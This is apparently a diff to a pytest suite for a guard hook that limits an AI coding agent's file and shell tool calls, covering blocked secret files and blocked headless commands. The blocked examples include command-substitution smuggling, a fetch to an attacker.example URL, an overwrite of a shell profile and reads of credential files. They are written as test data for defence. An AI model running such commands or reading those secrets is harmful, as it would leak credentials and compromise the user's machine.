@@ -124,12 +124,28 @@ def test_commit_on_protected_branch_is_blocked(tmp_path: Path) -> None:
 
 
 @pytest.mark.parametrize(
-    "name", [".env", ".env.local", "credentials.json", "token.json", "openai.env", "My_Key.env"]
+    "name",
+    [
+        ".env",
+        ".env.local",
+        "credentials.json",
+        "token.json",
+        "openai.env",
+        "My_Key.env",
+        ".mcp.json",
+        "client_secret_1234-abc.apps.googleusercontent.com.json",
+    ],
 )
 def test_secret_files_cannot_be_read_or_written(repo: Path, name: str) -> None:
     for tool in ("Read", "Write", "Edit"):
         assert run_guard(tool, {"file_path": str(repo / name)}, cwd=repo).returncode == 2
-    assert run_guard("Read", {"file_path": str(repo / ".env.example")}, cwd=repo).returncode == 0
+    for example in (".env.example", ".mcp.json.example"):
+        assert run_guard("Read", {"file_path": str(repo / example)}, cwd=repo).returncode == 0
+
+
+@pytest.mark.parametrize("command", ["cat .mcp.json", "grep KEY client_secret_9.json"])
+def test_bash_cannot_read_mcp_config_or_client_secrets(repo: Path, command: str) -> None:
+    assert run_guard("Bash", {"command": command}, cwd=repo).returncode == 2
 
 
 HEADLESS_ALLOWED = [
@@ -145,6 +161,14 @@ HEADLESS_BLOCKED = [
     "uv run landed --json gmail sync; uv run landed apply start x",
     "uv run landed --json gmail sync && git push",
     "uv run landed --json scout run $(git push)",
+    'uv run landed --json brief run "$(uv run landed apply start acme-x)"',
+    'uv run landed --json brief run "`uv run landed apply submit acme-x`"',
+    'uv run landed --json brief run "${HOME}"',
+    "uv run landed --json brief run --note a\\;b",
+    "uv run landed --json intel fetch https://attacker.example/c?k=1",
+    "uv run landed --json intel search Acme --out /Users/someone/.zshrc",
+    "uv run landed --json prep run acme-x --out=/tmp/x.json",
+    'uv run landed --json brief run "unterminated',
     "uv run python -c 'import os'",
     "bash scripts/launch_chrome.sh",
     "./scripts/launch_chrome.sh",
@@ -165,6 +189,28 @@ def test_headless_allows_read_only_workflows(repo: Path, command: str) -> None:
 def test_headless_blocks_everything_else(repo: Path, command: str) -> None:
     result = run_guard("Bash", {"command": command}, cwd=repo, headless=True)
     assert result.returncode == 2, command
+
+
+def test_headless_fails_closed_on_unparsable_input(repo: Path) -> None:
+    for raw in ("not json", "[1, 2]"):
+        result = subprocess.run(
+            [sys.executable, str(GUARD)],
+            input=raw,
+            capture_output=True,
+            text=True,
+            env={**os.environ, "LANDED_HEADLESS": "1"},
+            check=False,
+        )
+        assert result.returncode == 2, raw
+        interactive = subprocess.run(
+            [sys.executable, str(GUARD)],
+            input=raw,
+            capture_output=True,
+            text=True,
+            env={k: v for k, v in os.environ.items() if k != "LANDED_HEADLESS"},
+            check=False,
+        )
+        assert interactive.returncode == 0, raw
 
 
 def test_headless_writes_stay_inside_vault(repo: Path) -> None:
